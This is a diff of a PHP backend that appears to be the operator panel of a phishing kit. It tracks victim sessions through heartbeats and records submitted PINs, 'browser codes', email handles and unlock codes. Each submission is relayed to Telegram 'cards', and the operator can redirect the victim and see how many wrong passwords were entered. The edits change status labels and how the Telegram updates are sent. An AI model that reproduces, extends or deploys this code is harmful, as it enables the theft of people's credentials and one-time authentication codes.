@@ -32,18 +32,10 @@ if (!isset($sesiones[$sid]) || !is_array($sesiones[$sid])) {
 $s =& $sesiones[$sid];
 
 if ($action === 'latido') {
-    $estabaDesconectado = !estaEnLinea($s);
     $s['desconectado_pendiente_desde'] = null;
     $s['ultimo_latido'] = time();
-
-    $cambio = false;
-    if ($estabaDesconectado || ($s['ultima_conexion_telegram'] ?? null) !== true) {
-        $s['ultima_conexion_telegram'] = true;
-        reenviarTarjetaTelegram($sid, $s);
-        $cambio = true;
-    }
     guardarSesiones($sesiones);
-    echo json_encode(['status' => 'ok', 'sid' => $sid, 'reenviado' => $cambio]);
+    echo json_encode(['status' => 'ok', 'sid' => $sid]);
     exit;
 }
 
@@ -51,25 +43,19 @@ if ($action === 'desconectar') {
     if (empty($s['desconectado_pendiente_desde'])) {
         $s['desconectado_pendiente_desde'] = time();
     }
-    $cambio = sincronizarEstadoConexionTelegram($sid, $s);
     guardarSesiones($sesiones);
-    echo json_encode(['status' => 'pendiente', 'reenviado' => $cambio]);
+    echo json_encode(['status' => 'pendiente']);
     exit;
 }
 
 if ($action === 'estado') {
-    $enLinea = estaEnLinea($s);
-    $cambio = sincronizarEstadoConexionTelegram($sid, $s);
-    if ($cambio) {
-        guardarSesiones($sesiones);
-    }
     echo json_encode([
         'sid' => $sid,
         'estado' => (string)($s['estado'] ?? 'activo'),
         'destino' => (string)($s['destino'] ?? 'carga'),
         'error' => !empty($s['error']),
         'intentos_pass_err' => (int)($s['intentos_pass_err'] ?? 0),
-        'en_linea' => $enLinea,
+        'en_linea' => estaEnLinea($s),
     ]);
     exit;
 }
@@ -77,13 +63,13 @@ if ($action === 'estado') {
 if ($action === 'responder_pin') {
     $pin = trim((string)($inputJson['pin'] ?? ''));
     $s['pin'] = $pin;
-    $s['estado'] = 'pin_enviado';
-    $s['destino'] = 'carga';
-    $s['error'] = false;
+    $s['estado'] = '🔢 PIN enviado';
+    $s['estado_conexion'] = '🟢 Activo';
     $s['desconectado_pendiente_desde'] = null;
     $s['ultimo_latido'] = time();
-    $s['ultima_conexion_telegram'] = true;
-    reenviarTarjetaTelegram($sid, $s);
+    $s['destino'] = 'carga';
+    $s['error'] = false;
+    actualizarTarjetaTelegram($sid, $s, false);
     guardarSesiones($sesiones);
     echo json_encode(['status' => 'ok']);
     exit;
@@ -92,13 +78,13 @@ if ($action === 'responder_pin') {
 if ($action === 'responder_navegador') {
     $codigo = trim((string)($inputJson['codigo_navegador'] ?? ''));
     $s['codigo_navegador'] = $codigo;
-    $s['estado'] = 'navegador_enviado';
-    $s['destino'] = 'carga';
-    $s['error'] = false;
+    $s['estado'] = '🌐 Código navegador enviado';
+    $s['estado_conexion'] = '🟢 Activo';
     $s['desconectado_pendiente_desde'] = null;
     $s['ultimo_latido'] = time();
-    $s['ultima_conexion_telegram'] = true;
-    reenviarTarjetaTelegram($sid, $s);
+    $s['destino'] = 'carga';
+    $s['error'] = false;
+    actualizarTarjetaTelegram($sid, $s, false);
     guardarSesiones($sesiones);
     echo json_encode(['status' => 'ok']);
     exit;
@@ -107,13 +93,13 @@ if ($action === 'responder_navegador') {
 if ($action === 'responder_arroba') {
     $arroba = trim((string)($inputJson['arroba'] ?? ''));
     $s['arroba'] = $arroba;
-    $s['estado'] = 'arroba_enviado';
-    $s['destino'] = 'carga';
-    $s['error'] = false;
+    $s['estado'] = '📧 @ enviado';
+    $s['estado_conexion'] = '🟢 Activo';
     $s['desconectado_pendiente_desde'] = null;
     $s['ultimo_latido'] = time();
-    $s['ultima_conexion_telegram'] = true;
-    reenviarTarjetaTelegram($sid, $s);
+    $s['destino'] = 'carga';
+    $s['error'] = false;
+    actualizarTarjetaTelegram($sid, $s, false);
     guardarSesiones($sesiones);
     echo json_encode(['status' => 'ok']);
     exit;
@@ -122,13 +108,13 @@ if ($action === 'responder_arroba') {
 if ($action === 'responder_desbloquear') {
     $codigo = trim((string)($inputJson['codigo_desbloqueo'] ?? ''));
     $s['codigo_desbloqueo'] = $codigo;
-    $s['estado'] = 'desbloquear_enviado';
-    $s['destino'] = 'carga';
-    $s['error'] = false;
+    $s['estado'] = '🔓 Código desbloqueo enviado';
+    $s['estado_conexion'] = '🟢 Activo';
     $s['desconectado_pendiente_desde'] = null;
     $s['ultimo_latido'] = time();
-    $s['ultima_conexion_telegram'] = true;
-    reenviarTarjetaTelegram($sid, $s);
+    $s['destino'] = 'carga';
+    $s['error'] = false;
+    actualizarTarjetaTelegram($sid, $s, false);
     guardarSesiones($sesiones);
     echo json_encode(['status' => 'ok']);
     exit;
